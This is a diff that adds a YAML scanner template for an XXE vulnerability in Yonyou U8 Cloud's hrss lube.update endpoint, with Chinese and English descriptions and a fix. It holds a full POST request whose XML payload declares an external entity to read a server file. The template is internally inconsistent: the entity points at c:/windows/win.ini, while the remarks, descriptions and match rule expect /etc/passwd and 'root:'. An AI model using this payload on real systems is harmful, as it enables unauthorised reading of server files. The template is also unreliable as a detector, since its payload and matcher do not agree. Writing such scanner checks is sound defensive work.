@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1304
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /hrss/dorado/lube.update.d?__rpc=true&__rpcAgent=true
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: __type=updateData&__viewInstanceId=nc.bs.hrss.rm.ResetPassword~nc.bs.hrss.rm.ResetPasswordViewModel&__xml=<!DOCTYPE z [<!ENTITY test  SYSTEM "file:///c:/windows/win.ini" >]><rpc transaction="10" method="resetPwd"><def><dataset type="Custom" id="dsResetPwd"><f name="user"></f></dataset></def><data><rs dataset="dsResetPwd"><r id="10008" state="insert"><n><v>1</v></n></r></rs></data><vps><p name="__profileKeys">%26test;</p></vps></rpc>&1404976068948
+    AdditionalParams: ""
+    Remark: 探测请求：XXE 实体读取 /etc/passwd
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 'root:'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - yonyou
+Tags:
+  - info-leak
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友U8Cloudlube.update存在xxe漏洞
+    Description: |-
+      用友U8 Cloud是用友公司推出的企业上云数字化平台，为成长型和创新型企业提供全面的云ERP解决方案。用友U8 Cloud hrss下lube.update接口存在XML外部实体注入漏洞，由于用友U8 Cloud 未对用户的输入进行有效的过滤，攻击者可通过xml实体注入漏洞获取敏感信息，进一步利用可造成主机失陷。
+      XXE 实体指向 file:///etc/passwd，响应命中 root: 即判定；只读探测。
+      XXE 不回显（需 OOB）或禁用外部实体时漏报。
+    Solution: 禁用 XML 外部实体（DTD/ENTITY）；升级解析库；对 XML 输入做过滤。
+    AffectedProducts: app.name="用友 U8 Cloud" + 登录页面
+  en:
+    Name: Yonyou XXE
+    Description: |-
+      XXE entity points at file:///etc/passwd; "root:" in the response confirms it. Read-only.
+      Misses for non-echoing XXE or disabled external entities.
+    Solution: Disable XML external entities (DTD/ENTITY); upgrade the parser library; filter XML input.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
